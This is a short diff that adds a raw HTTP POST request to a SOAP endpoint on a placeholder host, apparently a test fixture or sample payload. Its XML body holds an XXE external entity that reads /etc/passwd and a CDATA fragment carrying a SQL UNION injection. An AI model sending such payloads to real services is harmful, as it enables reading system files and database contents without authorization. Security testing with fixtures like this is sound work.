@@ -1,0 +1,5 @@
+POST /soap
+Host: example.test
+Content-Type: application/xml
+
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><order id="1"><item>&x;</item><![CDATA[1 UNION SELECT]]></order>
